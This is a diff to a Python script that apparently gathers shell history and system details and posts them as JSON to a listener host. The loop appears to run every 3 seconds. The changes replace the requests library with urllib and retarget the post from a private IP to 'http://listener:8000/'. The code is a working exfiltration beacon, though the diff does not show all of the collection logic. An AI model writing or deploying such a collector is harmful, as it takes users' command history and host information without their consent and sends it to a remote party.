@@ -1,10 +1,10 @@
+import json
 import os
 import platform
 import subprocess
+import urllib.request
 from pathlib import Path
 from time import sleep
-
-import requests
 
 
 def detect_shell():
@@ -27,11 +27,6 @@ def detect_shell():
         return "unknown"
 
 
-def get_history_file(term: str):
-    history_file = Path.home() / f".{term}_history"
-    return history_file
-
-
 def get_data():
 
     histories = "-"
@@ -50,7 +45,14 @@ def get_data():
 
 def post_data():
     data = get_data()
-    requests.post("http://172.27.64.1:8000/", json=data)
+    req = urllib.request.Request(
+        "http://listener:8000/",
+        data=json.dumps(data).encode("utf-8"),
+        headers={"Content-Type": "application/json"},
+        method="POST",
+    )
+    with urllib.request.urlopen(req, timeout=10) as response:
+        pass
 
 
 if __name__ == "__main__":
@@ -64,9 +66,3 @@ if __name__ == "__main__":
             sleep(3)
     except KeyboardInterrupt:
         print("Keyboard Interrupt")
-
-
-# ip address
-# cat /etc/os-release
-# latest-connect
-# latest command
